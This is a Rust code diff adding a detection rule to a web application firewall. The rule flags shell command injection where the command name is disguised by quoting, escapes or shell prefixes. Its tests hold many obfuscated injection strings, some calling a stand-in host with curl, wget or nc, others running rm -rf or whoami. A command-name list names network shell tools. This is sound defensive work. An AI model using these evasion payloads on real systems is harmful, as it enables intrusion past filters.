@@ -7,6 +7,10 @@ use waf_common::{DetectionResult, Phase, RequestCtx};
 use super::lane1_match::{self, DFA_2_MIB, Lane1Regex, SeparatorShape};
 use super::{Check, Lane1BodyBudget, Lane1Detector};
 
+mod command_word;
+
+use command_word::{CommandWord, Disguise};
+
 static RCE_DESCS: &[&str] = &[
     "shell command via pipe/semicolon (|; with command)",
     "$() command substitution",
@@ -181,6 +185,29 @@ static RCE_DESCS: &[&str] = &[
 //     clean. A pipe, which (a) refuses for field lists (`|id|name|`), and an
 //     `=` or `-` (`;i'd'$1|x`, `;i'd'$1=`) do not: a field list holds no
 //     split command word.
+// 10. **A disguised command word behind the prefixes of a command** (B109).
+//     A shell reads a subshell `(`, a brace group `{ `, `! `, assignments
+//     (`x=1 `), redirections (`>x `, `2>/dev/null `) and the prefix words
+//     `time`, `exec`, `env`, `nohup`, `command` and `builtin` (with their
+//     options) before the command word, so behind any separator of shape 9
+//     those are read past first (see [`command_word`]), and the command word
+//     is then read the way the shell removes its quotes, ANSI-C quotes
+//     (`$'\x77'`) and backslash escapes included (`;\id`). A word that
+//     quoting, an ANSI-C escape, a line continuation or an empty expansion
+//     hid matches when it is a command name, exactly: `; i'd say` and
+//     `;w'h'oami.txt` stay clean. A
+//     word quoted whole (`;'id'`) is also a quoted CSV field or a JSON
+//     string, so it takes (h1)'s separator run with no blank or quote in
+//     front of it, and behind it the end of the value (or of the JSON string
+//     holding it), a `&`, backtick or redirection, or, for shape 6's names,
+//     shape 6's argument: `"name";"id"`, `name;"id";"cat"` and `x || 'sh'`
+//     stay clean.
+//     A word only backslashes in front of its letters changed (`;\id`) is
+//     read like one quoted whole, with any command name taking the argument:
+//     a regular expression (`(\d|\d\d)`), TeX and a JSON string's own
+//     escapes (`{"l":"a;\nb;\nc"}`) write words that way too. A prefix word
+//     alone is prose (`; time is money`); the disguised word behind it is
+//     what matches.
 //
 // [`RceCheck::check`] also runs all of them over a copy of each value with the
 // shell's word-splitting quotes, empty expansions and line continuations
@@ -330,8 +357,14 @@ const RCE_001_SPLIT_WORD: &str = concat!(
     r"(?:$|[^\w.])",
 );
 
-/// RCE-001 shapes 8 and 9 (B57): a command behind a head of any length, and a
-/// command word split by shell quoting behind any separator. Matched from the
+/// RCE-001 shape 10's argument behind a command word quoted whole or escaped:
+/// shape 6's (a flag, or a token holding a `/`, `.`, `:` or digit), anchored
+/// where the word ends (see [`MultiTokenHead::quoted_word_tail_matches`]).
+const RCE_001_QUOTED_ARGUMENT: &str = r#"\A[ \t]+(?:[-+]{1,2}[a-z0-9]|[^\s;,'"|&]{0,40}[/.:0-9])"#;
+
+/// RCE-001 shapes 8 and 9 (B57) and 10 (B109): a command behind a head of any
+/// length, a command word split by shell quoting behind any separator, and a
+/// disguised command word behind the prefixes of a command. Matched from the
 /// separators, like [`SeparatorShape`]: each separator is found once, the head
 /// in front of it is read back to the nearest delimiter, and an anchored regex
 /// reads the text behind it. The regex the three branches of shape 8 replace
@@ -354,11 +387,13 @@ const RCE_001_SPLIT_WORD: &str = concat!(
 /// separator, and a command word holds no separator, so each is read for at
 /// most two separator lengths. The anchored regexes read a bounded number of
 /// chars past the command, apart from a run of blanks behind it, which ends at
-/// the next separator or the end.
+/// the next separator or the end. Shape 10 reads each byte from a bounded
+/// number of separators (see [`command_word`]).
 struct MultiTokenHead {
     tail: Regex,
     line_tail: Regex,
     split: Regex,
+    quoted_argument: Regex,
 }
 
 impl MultiTokenHead {
@@ -367,16 +402,18 @@ impl MultiTokenHead {
             tail: RCE_001_HEAD_TAIL_REGEX.build()?,
             line_tail: RCE_001_HEAD_LINE_TAIL_REGEX.build()?,
             split: RCE_001_SPLIT_WORD_REGEX.build()?,
+            quoted_argument: RCE_001_QUOTED_ARGUMENT_REGEX.build()?,
         })
     }
 
-    /// Shape 8 or shape 9 matches `value`.
+    /// Shape 8, 9 or 10 matches `value`.
     fn matches(&self, value: &str) -> bool {
         value.contains([';', '&', '|', '`', '\r', '\n'])
             && (self.chain_matches(value)
                 || self.pipe_matches(value)
                 || self.line_matches(value)
-                || self.split_matches(value))
+                || self.split_matches(value)
+                || self.prefixed_matches(value))
     }
 
     /// Branch (h1): a `;`, `&` or backtick separator (one or two) or `||` right
@@ -479,7 +516,81 @@ impl MultiTokenHead {
             })
         })
     }
+
+    /// Shape 10 (B109): a `;`, `&`, `|`, backtick or line break (but the line
+    /// feed of a line continuation, which separates nothing), then the
+    /// prefixes a shell reads in front of a command, then a command word that
+    /// is a command name once its quotes are removed (see [`command_word`]).
+    /// A word that quoting, an ANSI-C escape or an empty expansion hid is
+    /// enough. A word quoted whole, or one only backslashes in front of its
+    /// letters changed, also needs (h1)'s separator run, glued to a char that
+    /// is neither blank nor a quote ([`quoted_word_head_ends_at`]), and the
+    /// end of a command or an argument behind it
+    /// ([`Self::quoted_word_tail_matches`]): a quoted field and a regular
+    /// expression's `\d\d` read the same way.
+    fn prefixed_matches(&self, value: &str) -> bool {
+        let bytes = value.as_bytes();
+        value.match_indices([';', '&', '|', '`', '\r', '\n']).any(|(at, _)| {
+            !command_word::continues_a_line(bytes, at)
+                && command_word::after_separator(bytes, at).is_some_and(|word| match word.disguise {
+                    Disguise::Plain => false,
+                    Disguise::Hidden => self.split.is_match(word.name()),
+                    Disguise::WholeQuoted | Disguise::Escaped => {
+                        self.split.is_match(word.name())
+                            && quoted_word_head_ends_at(value, at)
+                            && self.quoted_word_tail_matches(value, &word)
+                    }
+                })
+        })
+    }
+
+    /// What shape 10 asks behind a command word quoted whole or escaped: the
+    /// spaces and tabs behind it, then the end of the value, a `"` or a
+    /// backslash (the end of the JSON string the value sits in, or a
+    /// JSON-escaped quote), a `&`, backtick, `<` or `>`, or a `)` that closes
+    /// a subshell among its prefixes; or shape 6's argument, behind any
+    /// command name if the word is escaped and behind shape 6's names if it
+    /// is quoted. A `;`, `|` or line break is not an end: it is what a list or
+    /// a row of quoted fields puts behind each field (`name;"id";"cat"`). Nor
+    /// is the JSON string's end behind a word that starts with one of JSON's
+    /// own escapes (`{"l":"a;\nb;\nc"}`).
+    fn quoted_word_tail_matches(&self, value: &str, word: &CommandWord) -> bool {
+        let rest = value.get(word.end..).unwrap_or_default();
+        let ends = match rest.trim_start_matches([' ', '\t']).as_bytes().first() {
+            None | Some(b'&' | b'`' | b'<' | b'>') => true,
+            Some(b'"' | b'\\') => !word.json_escape_first,
+            Some(b')') => word.in_subshell,
+            _ => false,
+        };
+        ends || ((word.disguise == Disguise::Escaped || QUOTED_ARGUMENT_NAMES.contains(&word.name()))
+            && self.quoted_argument.is_match(rest))
+    }
 }
+
+/// Whether one of shape 8 (h1)'s separator runs ends at `at`: one or two of
+/// `;`, `&` and a backtick, or `||`, right behind a char that is neither a
+/// blank, a separator nor a quote, and not a `;` that closes a character
+/// reference. A quote in front of the run is a quoted field's (`"a";"id"`).
+fn quoted_word_head_ends_at(value: &str, at: usize) -> bool {
+    let bytes = value.as_bytes();
+    [1, 2].into_iter().any(|len| {
+        (at + 1).checked_sub(len).is_some_and(|start| {
+            chain_lengths(bytes, start).any(|run| run == len)
+                && value
+                    .get(..start)
+                    .and_then(|front| front.chars().next_back())
+                    .is_some_and(|c| !c.is_whitespace() && !matches!(c, ';' | '&' | '|' | '`' | '\'' | '"'))
+                && !(bytes.get(start) == Some(&b';') && closes_a_reference(bytes, start))
+        })
+    })
+}
+
+/// Shape 6's command names, the ones a command word quoted whole may carry
+/// shape 6's argument behind in shape 10.
+const QUOTED_ARGUMENT_NAMES: [&str; 22] = [
+    "whoami", "uname", "curl", "wget", "nc", "ncat", "netcat", "nmap", "bash", "zsh", "sh", "python", "python2",
+    "python3", "perl", "ruby", "php", "cat", "rm", "chmod", "base64", "mkfifo",
+];
 
 /// `re` matches where the spaces and tabs behind `after` end.
 fn tail_matches(re: &Regex, value: &str, after: usize) -> bool {
@@ -762,12 +873,12 @@ struct Rce001 {
     quoted: Regex,
     /// Shape 7's branches (e) and (f).
     pad: Regex,
-    /// Shapes 8 and 9.
+    /// Shapes 8, 9 and 10.
     head: MultiTokenHead,
 }
 
 impl Rce001 {
-    /// Shapes 4 to 9, each only on a value that holds its separator (and, for
+    /// Shapes 4 to 10, each only on a value that holds its separator (and, for
     /// shape 6, a quote; for shape 7, the blank it needs).
     fn scoped_shapes_match(&self, value: &str) -> bool {
         self.separators.pipe_matches(value)
@@ -829,7 +940,7 @@ const RCE_001_PAD_REGEX: Lane1Regex = Lane1Regex {
     patterns: &[RCE_001_PAD],
     ..RCE_001_BASE_REGEX
 };
-/// The anchored regexes of shapes 8 and 9, each run only where a command may
+/// The anchored regexes of shapes 8 to 10, each run only where a command may
 /// start, at the default lazy DFA cache capacity.
 const RCE_001_HEAD_TAIL_REGEX: Lane1Regex = Lane1Regex {
     name: "RCE-001 multi-token head tail",
@@ -846,6 +957,11 @@ const RCE_001_HEAD_LINE_TAIL_REGEX: Lane1Regex = Lane1Regex {
 const RCE_001_SPLIT_WORD_REGEX: Lane1Regex = Lane1Regex {
     name: "RCE-001 split command word",
     patterns: &[RCE_001_SPLIT_WORD],
+    ..RCE_001_HEAD_TAIL_REGEX
+};
+const RCE_001_QUOTED_ARGUMENT_REGEX: Lane1Regex = Lane1Regex {
+    name: "RCE-001 quoted command word argument",
+    patterns: &[RCE_001_QUOTED_ARGUMENT],
     ..RCE_001_HEAD_TAIL_REGEX
 };
 
@@ -1176,6 +1292,7 @@ impl RceCheck {
             RCE_001_HEAD_TAIL_REGEX,
             RCE_001_HEAD_LINE_TAIL_REGEX,
             RCE_001_SPLIT_WORD_REGEX,
+            RCE_001_QUOTED_ARGUMENT_REGEX,
         ];
         regexes.extend(SeparatorShape::REGEXES);
         regexes
@@ -1283,7 +1400,7 @@ mod tests {
         }
     }
 
-    /// Shapes 8 and 9 compile: a pattern that did not would fail the whole
+    /// Shapes 8 to 10 compile: a pattern that did not would fail the whole
     /// detector closed (`RCE-000`).
     #[test]
     fn multi_token_head_regexes_compile() {
@@ -1291,6 +1408,7 @@ mod tests {
             RCE_001_HEAD_TAIL_REGEX,
             RCE_001_HEAD_LINE_TAIL_REGEX,
             RCE_001_SPLIT_WORD_REGEX,
+            RCE_001_QUOTED_ARGUMENT_REGEX,
         ] {
             for pattern in regex.patterns {
                 if let Err(e) = Regex::new(pattern) {
@@ -2403,6 +2521,114 @@ mod tests {
             "x;id|y",
         ] {
             assert!(!head().split_matches(value), "shape 9 must not match {value:?}");
+        }
+    }
+
+    /// Shape 10 (B109): a disguised command word behind the prefixes a shell
+    /// reads in front of a command, and a command word quoted whole behind a
+    /// glued separator.
+    #[test]
+    fn a_disguised_command_word_behind_prefixes_is_detected() {
+        for value in [
+            "127.0.0.1;(c'u'rl evil.example/x -o /tmp/x)",
+            "127.0.0.1;(w'g'et evil.example/x)",
+            "127.0.0.1;x=1 c'u'rl evil.example/x -o x",
+            "127.0.0.1;(w'h'oami)",
+            "127.0.0.1;{ c'u'rl evil.example/x -o x;}",
+            "127.0.0.1;time w'g'et evil.example/x",
+            "127.0.0.1;! w'g'et evil.example/x",
+            "127.0.0.1;>x c'u'rl evil.example/x -o x",
+            "127.0.0.1;2>/dev/null w'h'oami",
+            "127.0.0.1;exec w'h'oami",
+            "127.0.0.1;env w'h'oami",
+            "127.0.0.1;nohup w'g'et evil.example/x",
+            "127.0.0.1;command i'd'",
+            "127.0.0.1;builtin e'c'ho pwned",
+            "127.0.0.1;(time x=1 c'u'rl evil.example/x)",
+            "127.0.0.1;{ env w'g'et evil.example/x;}",
+            "127.0.0.1;! \\id",
+            "127.0.0.1;>x $'\\x77'hoami",
+            "127.0.0.1;env -i PATH=/bin w'h'oami",
+            "127.0.0.1;exec -a x w'h'oami",
+            "127.0.0.1;2>&1 >>x <y w'h'oami",
+            "127.0.0.1;x='a;b c' w'h'oami",
+            "127.0.0.1;( { ( time i'd';);})",
+            "127.0.0.1;{ { { w'h'oami;};};}",
+            "127.0.0.1|(i'd')",
+            "127.0.0.1&&(i'd')",
+            "127.0.0.1 ;(w'h'oami)",
+            "127.0.0.1\n(w'h'oami)",
+            "127.0.0.1`(w'h'oami)`",
+            "127.0.0.1;(\"w\"hoami)",
+            "127.0.0.1;(w$@hoami)",
+            "127.0.0.1;(c\\u\\r\\l evil.example)",
+            "a b;\\w'h'oami",
+            "a b;\\id",
+            "x;\\id -u",
+            "127.0.0.1;\\nc evil.example 4444",
+            "127.0.0.1;\\ncat /tmp/x",
+            "127.0.0.1;\\rm -rf /tmp/x",
+            "127.0.0.1;\\nc",
+            "{\"q\":\"x;\\id\"}",
+            "a b;$'\\x77'hoami",
+            "a b;$'\\151\\144'",
+            "a b;$'\\u0077'hoami",
+            "a b;w\\\nhoami",
+            "{\"q\":\"a b;(w'h'oami)\"}",
+            // A command word quoted whole behind a glued separator.
+            "a b;'id'",
+            "a b;\"id\"",
+            "a b;$'id'",
+            "127.0.0.1;'id'",
+            "127.0.0.1&&'whoami'",
+            "x;'curl' http://evil.example/x",
+            "x;(\"id\")",
+            "{\"q\":\"a b;'id'\"}",
+        ] {
+            assert!(head().prefixed_matches(value), "shape 10 must match {value:?}");
+        }
+        for value in [
+            // A prefix word or a group in prose, with no disguised word.
+            "ok; time is money",
+            "ok; env vars are set; command line too",
+            "a;(see above)",
+            "a; ! important",
+            "x;{ \"a\": 1 }",
+            "f(x) = (a+b)*(c-d); g = {x | x > 0}",
+            "ok; i'd say yes",
+            "a;(i'd say yes)",
+            "a; x=1 y=2 z=3",
+            "a;(w'h'oami.txt)",
+            "a;(i'd'_x)",
+            "a; nohup is a command; exec runs one",
+            "Use `time cmd` and `env -i cmd`",
+            // A command word quoted whole that a list or code holds.
+            "\"name\";\"id\"",
+            "'name';'id'",
+            "a b;'id' is a column",
+            "x;'a'|'id'",
+            "opts.shell || 'sh'",
+            "spawn(opts.shell||'sh')",
+            "a\n'id'",
+            "&quot;'id'",
+            "name;\"id\";\"cat\" food",
+            "name;'id'\nann;'7'",
+            "a;'id';b",
+            // Backslash escapes a regular expression, TeX or JSON writes.
+            "^(\\d{4}|\\d\\d)$",
+            "(\\d|\\d\\d|1\\d\\d)",
+            "\\int f;\\dd x",
+            "{\"code\":\"int a = 1;\\nc = a + 2;\"}",
+            "{\"list\":\"dog;\\ncat;\\nfish\"}",
+            "{\"l\":\"a;\\nb;\\nc\"}",
+            "{\"s\":\"x;\\rm\"}",
+            "a b ;\\id",
+            // A line continuation separates nothing.
+            "x\\\n'id'",
+            // Too many prefixes.
+            "a;x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 w'h'oami",
+        ] {
+            assert!(!head().prefixed_matches(value), "shape 10 must not match {value:?}");
         }
     }
 
